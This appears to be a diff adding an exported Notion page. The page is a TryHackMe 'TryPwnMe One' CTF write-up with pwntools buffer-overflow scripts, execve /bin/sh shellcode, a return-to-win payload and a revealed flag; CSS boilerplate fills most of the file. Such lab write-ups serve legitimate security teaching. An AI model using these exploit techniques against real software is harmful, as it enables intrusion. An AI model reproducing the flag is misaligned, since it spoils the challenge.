@@ -1,0 +1,742 @@
+<html><head><meta http-equiv="Content-Type" content="text/html; charset=utf-8"/><title>TryPwnMe One</title><style>
+/* cspell:disable-file */
+/* webkit printing magic: print all background colors */
+html {
+	-webkit-print-color-adjust: exact;
+}
+* {
+	box-sizing: border-box;
+	-webkit-print-color-adjust: exact;
+}
+
+html,
+body {
+	margin: 0;
+	padding: 0;
+}
+@media only screen {
+	body {
+		margin: 2em auto;
+		max-width: 900px;
+		color: rgb(55, 53, 47);
+	}
+}
+
+body {
+	line-height: 1.5;
+	white-space: pre-wrap;
+}
+
+a,
+a.visited {
+	color: inherit;
+	text-decoration: underline;
+}
+
+.pdf-relative-link-path {
+	font-size: 80%;
+	color: #444;
+}
+
+h1,
+h2,
+h3 {
+	letter-spacing: -0.01em;
+	line-height: 1.2;
+	font-weight: 600;
+	margin-bottom: 0;
+}
+
+.page-title {
+	font-size: 2.5rem;
+	font-weight: 700;
+	margin-top: 0;
+	margin-bottom: 0.75em;
+}
+
+h1 {
+	font-size: 1.875rem;
+	margin-top: 1.875rem;
+}
+
+h2 {
+	font-size: 1.5rem;
+	margin-top: 1.5rem;
+}
+
+h3 {
+	font-size: 1.25rem;
+	margin-top: 1.25rem;
+}
+
+.source {
+	border: 1px solid #ddd;
+	border-radius: 3px;
+	padding: 1.5em;
+	word-break: break-all;
+}
+
+.callout {
+	border-radius: 10px;
+	padding: 1rem;
+}
+
+figure {
+	margin: 1.25em 0;
+	page-break-inside: avoid;
+}
+
+figcaption {
+	opacity: 0.5;
+	font-size: 85%;
+	margin-top: 0.5em;
+}
+
+mark {
+	background-color: transparent;
+}
+
+.indented {
+	padding-left: 1.5em;
+}
+
+hr {
+	background: transparent;
+	display: block;
+	width: 100%;
+	height: 1px;
+	visibility: visible;
+	border: none;
+	border-bottom: 1px solid rgba(55, 53, 47, 0.09);
+}
+
+img {
+	max-width: 100%;
+}
+
+@media only print {
+	img {
+		max-height: 100vh;
+		object-fit: contain;
+	}
+}
+
+@page {
+	margin: 1in;
+}
+
+.collection-content {
+	font-size: 0.875rem;
+}
+
+.collection-content td {
+	white-space: pre-wrap;
+	word-break: break-word;
+}
+
+.column-list {
+	display: flex;
+	justify-content: space-between;
+}
+
+.column {
+	padding: 0 1em;
+}
+
+.column:first-child {
+	padding-left: 0;
+}
+
+.column:last-child {
+	padding-right: 0;
+}
+
+.table_of_contents-item {
+	display: block;
+	font-size: 0.875rem;
+	line-height: 1.3;
+	padding: 0.125rem;
+}
+
+.table_of_contents-indent-1 {
+	margin-left: 1.5rem;
+}
+
+.table_of_contents-indent-2 {
+	margin-left: 3rem;
+}
+
+.table_of_contents-indent-3 {
+	margin-left: 4.5rem;
+}
+
+.table_of_contents-link {
+	text-decoration: none;
+	opacity: 0.7;
+	border-bottom: 1px solid rgba(55, 53, 47, 0.18);
+}
+
+table,
+th,
+td {
+	border: 1px solid rgba(55, 53, 47, 0.09);
+	border-collapse: collapse;
+}
+
+table {
+	border-left: none;
+	border-right: none;
+}
+
+th,
+td {
+	font-weight: normal;
+	padding: 0.25em 0.5em;
+	line-height: 1.5;
+	min-height: 1.5em;
+	text-align: left;
+}
+
+th {
+	color: rgba(55, 53, 47, 0.6);
+}
+
+ol,
+ul {
+	margin: 0;
+	margin-block-start: 0.6em;
+	margin-block-end: 0.6em;
+}
+
+li > ol:first-child,
+li > ul:first-child {
+	margin-block-start: 0.6em;
+}
+
+ul > li {
+	list-style: disc;
+}
+
+ul.to-do-list {
+	padding-inline-start: 0;
+}
+
+ul.to-do-list > li {
+	list-style: none;
+}
+
+.to-do-children-checked {
+	text-decoration: line-through;
+	opacity: 0.375;
+}
+
+ul.toggle > li {
+	list-style: none;
+}
+
+ul {
+	padding-inline-start: 1.7em;
+}
+
+ul > li {
+	padding-left: 0.1em;
+}
+
+ol {
+	padding-inline-start: 1.6em;
+}
+
+ol > li {
+	padding-left: 0.2em;
+}
+
+.mono ol {
+	padding-inline-start: 2em;
+}
+
+.mono ol > li {
+	text-indent: -0.4em;
+}
+
+.toggle {
+	padding-inline-start: 0em;
+	list-style-type: none;
+}
+
+/* Indent toggle children */
+.toggle > li > details {
+	padding-left: 1.7em;
+}
+
+.toggle > li > details > summary {
+	margin-left: -1.1em;
+}
+
+.selected-value {
+	display: inline-block;
+	padding: 0 0.5em;
+	background: rgba(206, 205, 202, 0.5);
+	border-radius: 3px;
+	margin-right: 0.5em;
+	margin-top: 0.3em;
+	margin-bottom: 0.3em;
+	white-space: nowrap;
+}
+
+.collection-title {
+	display: inline-block;
+	margin-right: 1em;
+}
+
+.page-description {
+	margin-bottom: 2em;
+}
+
+.simple-table {
+	margin-top: 1em;
+	font-size: 0.875rem;
+	empty-cells: show;
+}
+.simple-table td {
+	height: 29px;
+	min-width: 120px;
+}
+
+.simple-table th {
+	height: 29px;
+	min-width: 120px;
+}
+
+.simple-table-header-color {
+	background: rgb(247, 246, 243);
+	color: black;
+}
+.simple-table-header {
+	font-weight: 500;
+}
+
+time {
+	opacity: 0.5;
+}
+
+.icon {
+	display: inline-flex;
+	align-items: center;
+	justify-content: center;
+	max-width: 1.2em;
+	max-height: 1.2em;
+	text-decoration: none;
+	vertical-align: text-bottom;
+	margin-right: 0.5em;
+}
+
+img.icon {
+	border-radius: 3px;
+}
+
+.callout img.notion-static-icon {
+	width: 1em;
+	height: 1em;
+}
+
+.callout p {
+	margin: 0;
+}
+
+.callout h1,
+.callout h2,
+.callout h3 {
+	margin: 0 0 0.6rem;
+}
+
+.user-icon {
+	width: 1.5em;
+	height: 1.5em;
+	border-radius: 100%;
+	margin-right: 0.5rem;
+}
+
+.user-icon-inner {
+	font-size: 0.8em;
+}
+
+.text-icon {
+	border: 1px solid #000;
+	text-align: center;
+}
+
+.page-cover-image {
+	display: block;
+	object-fit: cover;
+	width: 100%;
+	max-height: 30vh;
+}
+
+.page-header-icon {
+	font-size: 3rem;
+	margin-bottom: 1rem;
+}
+
+.page-header-icon-with-cover {
+	margin-top: -0.72em;
+	margin-left: 0.07em;
+}
+
+.page-header-icon img {
+	border-radius: 3px;
+}
+
+.link-to-page {
+	margin: 1em 0;
+	padding: 0;
+	border: none;
+	font-weight: 500;
+}
+
+p > .user {
+	opacity: 0.5;
+}
+
+td > .user,
+td > time {
+	white-space: nowrap;
+}
+
+input[type="checkbox"] {
+	transform: scale(1.5);
+	margin-right: 0.6em;
+	vertical-align: middle;
+}
+
+p {
+	margin-top: 0.5em;
+	margin-bottom: 0.5em;
+}
+
+.image {
+	border: none;
+	margin: 1.5em 0;
+	padding: 0;
+	border-radius: 0;
+	text-align: center;
+}
+
+.code,
+code {
+	background: rgba(135, 131, 120, 0.15);
+	border-radius: 3px;
+	padding: 0.2em 0.4em;
+	border-radius: 3px;
+	font-size: 85%;
+	tab-size: 2;
+}
+
+code {
+	color: #eb5757;
+}
+
+.code {
+	padding: 1.5em 1em;
+}
+
+.code-wrap {
+	white-space: pre-wrap;
+	word-break: break-all;
+}
+
+.code > code {
+	background: none;
+	padding: 0;
+	font-size: 100%;
+	color: inherit;
+}
+
+blockquote {
+	font-size: 1em;
+	margin: 1em 0;
+	padding-left: 1em;
+	border-left: 3px solid rgb(55, 53, 47);
+}
+
+blockquote.quote-large {
+	font-size: 1.25em;
+}
+
+.bookmark {
+	text-decoration: none;
+	max-height: 8em;
+	padding: 0;
+	display: flex;
+	width: 100%;
+	align-items: stretch;
+}
+
+.bookmark-title {
+	font-size: 0.85em;
+	overflow: hidden;
+	text-overflow: ellipsis;
+	height: 1.75em;
+	white-space: nowrap;
+}
+
+.bookmark-text {
+	display: flex;
+	flex-direction: column;
+}
+
+.bookmark-info {
+	flex: 4 1 180px;
+	padding: 12px 14px 14px;
+	display: flex;
+	flex-direction: column;
+	justify-content: space-between;
+}
+
+.bookmark-image {
+	width: 33%;
+	flex: 1 1 180px;
+	display: block;
+	position: relative;
+	object-fit: cover;
+	border-radius: 1px;
+}
+
+.bookmark-description {
+	color: rgba(55, 53, 47, 0.6);
+	font-size: 0.75em;
+	overflow: hidden;
+	max-height: 4.5em;
+	word-break: break-word;
+}
+
+.bookmark-href {
+	font-size: 0.75em;
+	margin-top: 0.25em;
+}
+
+.sans { font-family: ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI Variable Display", "Segoe UI", Helvetica, "Apple Color Emoji", Arial, sans-serif, "Segoe UI Emoji", "Segoe UI Symbol"; }
+.code { font-family: "SFMono-Regular", Menlo, Consolas, "PT Mono", "Liberation Mono", Courier, monospace; }
+.serif { font-family: Lyon-Text, Georgia, ui-serif, serif; }
+.mono { font-family: iawriter-mono, Nitti, Menlo, Courier, monospace; }
+.pdf .sans { font-family: Inter, ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI Variable Display", "Segoe UI", Helvetica, "Apple Color Emoji", Arial, sans-serif, "Segoe UI Emoji", "Segoe UI Symbol", 'Twemoji', 'Noto Color Emoji', 'Noto Sans CJK JP'; }
+.pdf:lang(zh-CN) .sans { font-family: Inter, ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI Variable Display", "Segoe UI", Helvetica, "Apple Color Emoji", Arial, sans-serif, "Segoe UI Emoji", "Segoe UI Symbol", 'Twemoji', 'Noto Color Emoji', 'Noto Sans CJK SC'; }
+.pdf:lang(zh-TW) .sans { font-family: Inter, ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI Variable Display", "Segoe UI", Helvetica, "Apple Color Emoji", Arial, sans-serif, "Segoe UI Emoji", "Segoe UI Symbol", 'Twemoji', 'Noto Color Emoji', 'Noto Sans CJK TC'; }
+.pdf:lang(ko-KR) .sans { font-family: Inter, ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI Variable Display", "Segoe UI", Helvetica, "Apple Color Emoji", Arial, sans-serif, "Segoe UI Emoji", "Segoe UI Symbol", 'Twemoji', 'Noto Color Emoji', 'Noto Sans CJK KR'; }
+.pdf .code { font-family: Source Code Pro, "SFMono-Regular", Menlo, Consolas, "PT Mono", "Liberation Mono", Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK JP'; }
+.pdf:lang(zh-CN) .code { font-family: Source Code Pro, "SFMono-Regular", Menlo, Consolas, "PT Mono", "Liberation Mono", Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK SC'; }
+.pdf:lang(zh-TW) .code { font-family: Source Code Pro, "SFMono-Regular", Menlo, Consolas, "PT Mono", "Liberation Mono", Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK TC'; }
+.pdf:lang(ko-KR) .code { font-family: Source Code Pro, "SFMono-Regular", Menlo, Consolas, "PT Mono", "Liberation Mono", Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK KR'; }
+.pdf .serif { font-family: PT Serif, Lyon-Text, Georgia, ui-serif, serif, 'Twemoji', 'Noto Color Emoji', 'Noto Serif CJK JP'; }
+.pdf:lang(zh-CN) .serif { font-family: PT Serif, Lyon-Text, Georgia, ui-serif, serif, 'Twemoji', 'Noto Color Emoji', 'Noto Serif CJK SC'; }
+.pdf:lang(zh-TW) .serif { font-family: PT Serif, Lyon-Text, Georgia, ui-serif, serif, 'Twemoji', 'Noto Color Emoji', 'Noto Serif CJK TC'; }
+.pdf:lang(ko-KR) .serif { font-family: PT Serif, Lyon-Text, Georgia, ui-serif, serif, 'Twemoji', 'Noto Color Emoji', 'Noto Serif CJK KR'; }
+.pdf .mono { font-family: PT Mono, iawriter-mono, Nitti, Menlo, Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK JP'; }
+.pdf:lang(zh-CN) .mono { font-family: PT Mono, iawriter-mono, Nitti, Menlo, Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK SC'; }
+.pdf:lang(zh-TW) .mono { font-family: PT Mono, iawriter-mono, Nitti, Menlo, Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK TC'; }
+.pdf:lang(ko-KR) .mono { font-family: PT Mono, iawriter-mono, Nitti, Menlo, Courier, monospace, 'Twemoji', 'Noto Color Emoji', 'Noto Sans Mono CJK KR'; }
+.highlight-default {
+	color: rgba(44, 44, 43, 1);
+}
+.highlight-gray {
+	color: rgba(125, 122, 117, 1);
+	fill: rgba(125, 122, 117, 1);
+}
+.highlight-brown {
+	color: rgba(159, 118, 90, 1);
+	fill: rgba(159, 118, 90, 1);
+}
+.highlight-orange {
+	color: rgba(210, 123, 45, 1);
+	fill: rgba(210, 123, 45, 1);
+}
+.highlight-yellow {
+	color: rgba(203, 148, 52, 1);
+	fill: rgba(203, 148, 52, 1);
+}
+.highlight-teal {
+	color: rgba(80, 148, 110, 1);
+	fill: rgba(80, 148, 110, 1);
+}
+.highlight-blue {
+	color: rgba(56, 125, 201, 1);
+	fill: rgba(56, 125, 201, 1);
+}
+.highlight-purple {
+	color: rgba(154, 107, 180, 1);
+	fill: rgba(154, 107, 180, 1);
+}
+.highlight-pink {
+	color: rgba(193, 76, 138, 1);
+	fill: rgba(193, 76, 138, 1);
+}
+.highlight-red {
+	color: rgba(207, 81, 72, 1);
+	fill: rgba(207, 81, 72, 1);
+}
+.highlight-default_background {
+	color: rgba(44, 44, 43, 1);
+}
+.highlight-gray_background {
+	background: rgba(42, 28, 0, 0.07);
+}
+.highlight-brown_background {
+	background: rgba(139, 46, 0, 0.086);
+}
+.highlight-orange_background {
+	background: rgba(224, 101, 1, 0.129);
+}
+.highlight-yellow_background {
+	background: rgba(211, 168, 0, 0.137);
+}
+.highlight-teal_background {
+	background: rgba(0, 100, 45, 0.09);
+}
+.highlight-blue_background {
+	background: rgba(0, 124, 215, 0.094);
+}
+.highlight-purple_background {
+	background: rgba(102, 0, 178, 0.078);
+}
+.highlight-pink_background {
+	background: rgba(197, 0, 93, 0.086);
+}
+.highlight-red_background {
+	background: rgba(223, 22, 0, 0.094);
+}
+.block-color-default {
+	color: inherit;
+	fill: inherit;
+}
+.block-color-gray {
+	color: rgba(125, 122, 117, 1);
+	fill: rgba(125, 122, 117, 1);
+}
+.block-color-brown {
+	color: rgba(159, 118, 90, 1);
+	fill: rgba(159, 118, 90, 1);
+}
+.block-color-orange {
+	color: rgba(210, 123, 45, 1);
+	fill: rgba(210, 123, 45, 1);
+}
+.block-color-yellow {
+	color: rgba(203, 148, 52, 1);
+	fill: rgba(203, 148, 52, 1);
+}
+.block-color-teal {
+	color: rgba(80, 148, 110, 1);
+	fill: rgba(80, 148, 110, 1);
+}
+.block-color-blue {
+	color: rgba(56, 125, 201, 1);
+	fill: rgba(56, 125, 201, 1);
+}
+.block-color-purple {
+	color: rgba(154, 107, 180, 1);
+	fill: rgba(154, 107, 180, 1);
+}
+.block-color-pink {
+	color: rgba(193, 76, 138, 1);
+	fill: rgba(193, 76, 138, 1);
+}
+.block-color-red {
+	color: rgba(207, 81, 72, 1);
+	fill: rgba(207, 81, 72, 1);
+}
+.block-color-default_background {
+	color: inherit;
+	fill: inherit;
+}
+.block-color-gray_background {
+	background: rgba(240, 239, 237, 1);
+}
+.block-color-brown_background {
+	background: rgba(245, 237, 233, 1);
+}
+.block-color-orange_background {
+	background: rgba(251, 235, 222, 1);
+}
+.block-color-yellow_background {
+	background: rgba(249, 243, 220, 1);
+}
+.block-color-teal_background {
+	background: rgba(232, 241, 236, 1);
+}
+.block-color-blue_background {
+	background: rgba(229, 242, 252, 1);
+}
+.block-color-purple_background {
+	background: rgba(243, 235, 249, 1);
+}
+.block-color-pink_background {
+	background: rgba(250, 233, 241, 1);
+}
+.block-color-red_background {
+	background: rgba(252, 233, 231, 1);
+}
+.select-value-color-default { background-color: rgba(42, 28, 0, 0.07); }
+.select-value-color-gray { background-color: rgba(28, 19, 1, 0.11); }
+.select-value-color-brown { background-color: rgba(127, 51, 0, 0.156); }
+.select-value-color-orange { background-color: rgba(196, 88, 0, 0.203); }
+.select-value-color-yellow { background-color: rgba(209, 156, 0, 0.282); }
+.select-value-color-green { background-color: rgba(0, 96, 38, 0.156); }
+.select-value-color-blue { background-color: rgba(0, 118, 217, 0.203); }
+.select-value-color-purple { background-color: rgba(92, 0, 163, 0.141); }
+.select-value-color-pink { background-color: rgba(183, 0, 78, 0.152); }
+.select-value-color-red { background-color: rgba(206, 24, 0, 0.164); }
+
+.checkbox {
+	display: inline-flex;
+	vertical-align: text-bottom;
+	width: 16;
+	height: 16;
+	background-size: 16px;
+	margin-left: 2px;
+	margin-right: 5px;
+}
+
+.checkbox-on {
+	background-image: url("data:image/svg+xml;charset=UTF-8,%3Csvg%20width%3D%2216%22%20height%3D%2216%22%20viewBox%3D%220%200%2016%2016%22%20fill%3D%22none%22%20xmlns%3D%22http%3A%2F%2Fwww.w3.org%2F2000%2Fsvg%22%3E%0A%3Crect%20width%3D%2216%22%20height%3D%2216%22%20fill%3D%22%2358A9D7%22%2F%3E%0A%3Cpath%20d%3D%22M6.71429%2012.2852L14%204.9995L12.7143%203.71436L6.71429%209.71378L3.28571%206.2831L2%207.57092L6.71429%2012.2852Z%22%20fill%3D%22white%22%2F%3E%0A%3C%2Fsvg%3E");
+}
+
+.checkbox-off {
+	background-image: url("data:image/svg+xml;charset=UTF-8,%3Csvg%20width%3D%2216%22%20height%3D%2216%22%20viewBox%3D%220%200%2016%2016%22%20fill%3D%22none%22%20xmlns%3D%22http%3A%2F%2Fwww.w3.org%2F2000%2Fsvg%22%3E%0A%3Crect%20x%3D%220.75%22%20y%3D%220.75%22%20width%3D%2214.5%22%20height%3D%2214.5%22%20fill%3D%22white%22%20stroke%3D%22%2336352F%22%20stroke-width%3D%221.5%22%2F%3E%0A%3C%2Fsvg%3E");
+}
+	
+</style></head><body><article id="1d3e7660-b64c-80d4-8efb-ea97e5f6abf1" class="page sans"><header><h1 class="page-title"><strong>TryPwnMe One</strong></h1><p class="page-description"></p></header><div class="page-body"><p id="1d3e7660-b64c-802f-8280-ed48d88ed394" class="">
+</p><h1 id="1d3e7660-b64c-80ed-9229-d8e44b44ab93" class="">Try overflow me one</h1><figure id="1d3e7660-b64c-80e5-badf-dca605d77f85" class="image"><a href="TryPwnMe%20One/image.png"><img style="width:709.91162109375px" src="TryPwnMe%20One/image.png"/></a></figure><p id="1d3e7660-b64c-8069-889c-fc77b0f3704f" class="">It doesn’t have canery and PIE which means the address of functions remains same and can be vulnereable to bufferoverflow which is due to absence canary  </p><p id="1d3e7660-b64c-801b-9047-e0bf8c70038d" class="">
+</p><figure id="1d3e7660-b64c-80da-8495-ee9b6ec5e78a" class="image"><a href="TryPwnMe%20One/image%201.png"><img style="width:434.99249267578125px" src="TryPwnMe%20One/image%201.png"/></a></figure><p id="1d3e7660-b64c-8068-a80b-ff9f44bc76a0" class="">
+</p><p id="1d3e7660-b64c-80b0-8acb-e021de18801a" class="">Nothing interesting than main functions</p><figure id="1d3e7660-b64c-8078-bb87-d209a72cbcf2" class="image"><a href="TryPwnMe%20One/image%202.png"><img style="width:614.9873046875px" src="TryPwnMe%20One/image%202.png"/></a></figure><p id="1d3e7660-b64c-80f9-9f53-d057e275de13" class="">You can see there is the usage of get’s function which is vulnerable to buffer overflow </p><figure id="1d3e7660-b64c-80cf-a491-eb32d7425ff2" class="image"><a href="TryPwnMe%20One/image%203.png"><img style="width:528.977783203125px" src="TryPwnMe%20One/image%203.png"/></a></figure><p id="1d3e7660-b64c-8016-910d-e414e02f6a83" class="">when analyzing the source code we can see that we have to overwrite the logic with other than 0 which is 1 ok let’s do that </p><figure id="1d3e7660-b64c-80d6-bb6d-d89032b1cca0" class="image"><a href="TryPwnMe%20One/image%204.png"><img style="width:602.9821166992188px" src="TryPwnMe%20One/image%204.png"/></a></figure><p id="1d3e7660-b64c-80f7-a561-c641a7884fe0" class="">This is wrthe sourcec code from the thm itself we can see that the size of buff is 0x10 which means what ever we write after that variable is written in other ovariable.  </p><figure id="1d3e7660-b64c-802b-9329-cd9b37831be6" class="image"><a href="TryPwnMe%20One/image%205.png"><img style="width:142.96888732910156px" src="TryPwnMe%20One/image%205.png"/></a></figure><p id="1d3e7660-b64c-8027-871a-f8cecdd11670" class="">also the size of stack is 0x30</p><p id="1d3e7660-b64c-8086-9668-d2f826e472c3" class="">now let’s make our payload to exploit this binary </p><p id="1d3e7660-b64c-8044-8bb2-f56e3ee9cf3a" class="">
+</p><p id="1d3e7660-b64c-8066-8bf2-e5114bec2770" class=""> This ts the payload </p><p id="1d3e7660-b64c-8015-b1d9-c9e461e82ac6" class="">from pwn import *</p><p id="1d3e7660-b64c-8096-a41d-c006ee1d869b" class="">context.binary = binary = ELF(&quot;./overflowme1&quot;)</p><p id="1d3e7660-b64c-8022-9050-daa6ed1b9524" class="">p = process()</p><p id="1d3e7660-b64c-80ed-9c5b-caba7bbb6c96" class="">buff_fill = b&quot;A&quot;*0x10 # this will fill the buffer<br/>variable_overwrite_size = 0x30 - 0x10</p><p id="1d3e7660-b64c-8073-a464-fac51fc233dc" class="">payload = buff_fill + variable_overwrite_size * b&quot;\x01&quot;<br/>print(payload)<br/>p.recv()<br/>p.sendline(payload)<br/>p.interactive()</p><p id="1d3e7660-b64c-80cb-a8f4-ff8812bec0f1" class="">let’s run it into the server</p><p id="1d3e7660-b64c-800b-823d-f646d4c8c187" class="">
+</p><figure id="1d3e7660-b64c-80aa-94fc-ffc779fb62c1" class="image"><a href="TryPwnMe%20One/image%206.png"><img style="width:709.9591674804688px" src="TryPwnMe%20One/image%206.png"/></a></figure><p id="1d3e7660-b64c-80d5-bc6b-e221022d78d2" class="">
+</p><h1 id="1d3e7660-b64c-80f1-8172-dc1c3fe2a3f2" class="">TryOverflowme 2</h1><figure id="1d3e7660-b64c-806a-986d-c23d50eb1ad3" class="image"><a href="TryPwnMe%20One/image%207.png"><img style="width:709.9948120117188px" src="TryPwnMe%20One/image%207.png"/></a></figure><p id="1d3e7660-b64c-807f-b84e-e4a2b129437b" class="">
+</p><p id="1d3e7660-b64c-8043-a688-cce37ceb61b7" class="">In this binary there is no stack canary no pie which means we may perform bufferoverflow attack since pie in disable the address of the function is depends upon the position</p><figure id="1d3e7660-b64c-80b2-81a2-ef596f9fc5d0" class="image"><a href="TryPwnMe%20One/image%208.png"><img style="width:709.9829711914062px" src="TryPwnMe%20One/image%208.png"/></a></figure><p id="1d3e7660-b64c-803b-9718-fdb54074c4b3" class="">this is the source code from the ghidra</p><figure id="1d3e7660-b64c-8045-835c-d59085d3d47d" class="image"><a href="TryPwnMe%20One/image%209.png"><img style="width:622.9987182617188px" src="TryPwnMe%20One/image%209.png"/></a></figure><p id="1d3e7660-b64c-8009-b338-d985eeaa2404" class="">
+</p><p id="1d3e7660-b64c-80a0-b75d-d140238edfa8" class="">we can see that this program is using the vulnureable function which is gets() and size of flag variable is 0x4 let’s create our payload where we have to put the value 0x59595959</p><p id="1d3e7660-b64c-80a3-a795-fbd6988bb4e5" class="">
+</p><figure id="1d3e7660-b64c-8034-b982-cbeb618eef40" class="image"><a href="TryPwnMe%20One/image%2010.png"><img style="width:709.9710693359375px" src="TryPwnMe%20One/image%2010.png"/></a></figure><p id="1d3e7660-b64c-801b-8b5f-d9f7bced68db" class="">damn ghidra shown us the wrong data the buffer size is 64 </p><p id="1d3e7660-b64c-805f-a5d0-d379e7b0ea31" class="">from pwn import *</p><p id="1d3e7660-b64c-8049-9033-f5d94bb4d41f" class="">context.binary = binary = ELF(&quot;./overflowme2&quot;)</p><p id="1d3e7660-b64c-80e7-b6c9-f68f5cc0ff1b" class="">buffer_fill = b&quot;A&quot;*64<br/>value = b&quot;\x59&quot;<br/>overwrite = 0x50 - 64</p><p id="1d3e7660-b64c-800f-8237-da26d2ed336d" class="">payload = buffer_fill + value*overwrite<br/>print(payload)<br/>p = process()<br/>p.recv()<br/>p.sendline(payload)<br/>p.interactive()</p><p id="1d3e7660-b64c-80ac-9dff-e6c400a07700" class="">
+</p><figure id="1d3e7660-b64c-80d3-92c2-e7c7e0efda53" class="image"><a href="TryPwnMe%20One/image%2011.png"><img style="width:709.9710693359375px" src="TryPwnMe%20One/image%2011.png"/></a></figure><p id="1d3e7660-b64c-804b-98c6-fc4b25ad1b71" class="">
+</p><p id="1d3e7660-b64c-8028-bd20-cc73083fdc55" class="">THM{why_just_the_A_have_all_theFun?}</p><p id="1d3e7660-b64c-8060-be72-d637414d9561" class="">
+</p><h1 id="1d3e7660-b64c-8066-9ad9-cf4a16b60840" class="">Try execme </h1><figure id="1d3e7660-b64c-801a-95c8-fecea4f9841f" class="image"><a href="TryPwnMe%20One/image%2012.png"><img style="width:709.9710693359375px" src="TryPwnMe%20One/image%2012.png"/></a></figure><p id="1d3e7660-b64c-802d-92eb-d2f3d610e37b" class="">we can see that there is no canary the program might be vulnureable to bufferoverflw also  no NX which means we can run the shellcode or any code from the stack </p><p id="1d3e7660-b64c-8012-9c31-dd0a30fe8ac9" class="">ok let’s exploit  this binary </p><figure id="1d3e7660-b64c-8085-9149-ff2a8d5c74e2" class="image"><a href="TryPwnMe%20One/image%2013.png"><img style="width:374.9664611816406px" src="TryPwnMe%20One/image%2013.png"/></a></figure><p id="1d3e7660-b64c-80d8-9ddf-e30935cc93d3" class="">Again there is no other interesting things than main</p><figure id="1d3e7660-b64c-8043-8b73-f1f2a818c794" class="image"><a href="TryPwnMe%20One/image%2014.png"><img style="width:703.9803466796875px" src="TryPwnMe%20One/image%2014.png"/></a></figure><p id="1d3e7660-b64c-8023-bc90-c796a83b45cd" class="">the size of stack is 0x400 which is enough for our shell . let’s write our exploit now </p><figure id="1d3e7660-b64c-8028-b9ad-fb21a4af19c4" class="image"><a href="TryPwnMe%20One/image%2015.png"><img style="width:449.9811706542969px" src="TryPwnMe%20One/image%2015.png"/></a></figure><p id="1d3e7660-b64c-80db-8682-df7eb4742a57" class="">the dicompile view from ghidra we can see that it is calling the buff as a function lol </p><p id="1d3e7660-b64c-8080-a958-dba070f8a39c" class="">let’s create our shell code and buffer will execute it it’s self</p><p id="1d3e7660-b64c-806c-bf57-fc58dfbdc962" class="">
+</p><p id="1d3e7660-b64c-8000-83c2-f58721ea1e51" class="">from pwn import *<br/>context.binary = binary = ELF(&quot;./tryexecme&quot;)<br/>shell_code = b&quot;\x50\x48\x31\xd2\x48\x31\xf6\x48\xbb\x2f\x62\x69\x6e\x2f\x2f\x73\x68\x53\x54\x5f\xb0\x3b\x0f\x05&quot;<br/>payload = shell_code<br/>p = process()<br/>p.recv()<br/>p.sendline(payload)<br/>p.interactive()</p><p id="1d3e7660-b64c-8017-93ef-c020584355cf" class="">
+</p><figure id="1d3e7660-b64c-808b-9f87-df2a56d50b18" class="image"><a href="TryPwnMe%20One/image%2016.png"><img style="width:709.9710693359375px" src="TryPwnMe%20One/image%2016.png"/></a></figure><p id="1d3e7660-b64c-80c4-8638-ec4d96c086b6" class="">
+</p><h1 id="1d3e7660-b64c-809d-9fc0-e8196f6197be" class="">Try retme</h1><figure id="1d3e7660-b64c-8088-8d9a-e7af50e5c6b0" class="image"><a href="TryPwnMe%20One/image%2017.png"><img style="width:709.947265625px" src="TryPwnMe%20One/image%2017.png"/></a></figure><p id="1d3e7660-b64c-802d-acc3-f885889d3439" class="">we can see that there is no canary which means there might be bufferoverflow vulnureability also there is no PIE which means the address of the functions remains same on every executation</p><figure id="1d3e7660-b64c-80d7-b3aa-c7c5a0fe62bc" class="image"><a href="TryPwnMe%20One/image%2018.png"><img style="width:396.9918518066406px" src="TryPwnMe%20One/image%2018.png"/></a></figure><p id="1d3e7660-b64c-803c-a3e0-dd4a348a410f" class="">There is win functions also vuln function we can see </p><figure id="1d3e7660-b64c-80b4-b9da-c196262db5f9" class="image"><a href="TryPwnMe%20One/image%2019.png"><img style="width:499.97509765625px" src="TryPwnMe%20One/image%2019.png"/></a></figure><p id="1d3e7660-b64c-8000-bb08-f815c2225065" class="">It’s calling the vuln functions let’s see what’s there is in the vuln function</p><figure id="1d3e7660-b64c-8037-9dce-cd7a9655cbf1" class="image"><a href="TryPwnMe%20One/image%2020.png"><img style="width:506.9761657714844px" src="TryPwnMe%20One/image%2020.png"/></a></figure><p id="1d3e7660-b64c-8009-a12d-dcd262e887f2" class="">we can see that the size of stack is 0x100 but it’s taking the space of 0x200 which is done by read function so here we can perform our bufferoverflow attack and return to win </p><figure id="1d3e7660-b64c-805d-9a47-df51406b163a" class="image"><a href="TryPwnMe%20One/image%2021.png"><img style="width:528.9896850585938px" src="TryPwnMe%20One/image%2021.png"/></a></figure><p id="1d3e7660-b64c-80c5-b8ca-f5ed1e5fc269" class="">In the win functions there is spawning shell ok let’s do our task now </p><figure id="1d3e7660-b64c-80e7-b950-d96a15940c6c" class="image"><a href="TryPwnMe%20One/image%2022.png"><img style="width:709.9591674804688px" src="TryPwnMe%20One/image%2022.png"/></a></figure><p id="1d3e7660-b64c-8091-b22e-e144863ab8ac" class="">we can see the offset is of 264 so now let’s write the exploit </p><figure id="1d3e7660-b64c-8055-83cb-f780ec299b08" class="image"><a href="TryPwnMe%20One/image%2023.png"><img style="width:621.9170532226562px" src="TryPwnMe%20One/image%2023.png"/></a></figure><p id="1d3e7660-b64c-806e-8ddb-f474efe501ad" class="">we are using object oriented programming so we are using ret then location of win </p><p id="1d3e7660-b64c-8088-8d5a-c916c574814a" class="">from pwn import *<br/>context.binary = binary = ELF(&quot;./tryretme&quot;)</p><p id="1d3e7660-b64c-800c-9a45-f0888be3cf80" class="">win_address = p64(0x00000000004011dd)<br/>ret_address =  p64(0x401180)<br/>stack_fill = b&quot;A&quot; * 264<br/>payload = stack_fill + ret_address + win_address</p><p id="1d3e7660-b64c-80fd-a0fb-d544332fe34c" class="">p = process()</p><p 